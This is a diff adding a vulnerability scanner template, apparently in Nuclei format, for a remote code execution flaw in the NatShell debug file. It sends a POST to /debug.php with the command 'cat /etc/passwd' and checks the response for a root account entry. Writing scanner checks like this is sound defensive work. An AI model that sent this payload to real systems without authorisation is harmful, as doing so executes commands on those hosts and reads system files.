@@ -1,0 +1,33 @@
+id: natshell-rce
+name: NatShell Debug File - Remote Code Execution
+author: pikpikcu
+severity: critical
+description: The NatShell debug file is susceptible to a remote code execution vulnerability.
+tags:
+- natshell
+- rce
+- vuln
+- nuclei
+references:
+- https://mp.weixin.qq.com/s/g4YNI6UBqIQcKL0TRkKWlw
+info:
+  cwe-id: CWE-77
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+requests:
+- method: POST
+  path:
+  - /debug.php
+  body: 'cmd=cat /etc/passwd
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:toor:[x*]:0:0)
+  - type: status
+    status:
+    - 200
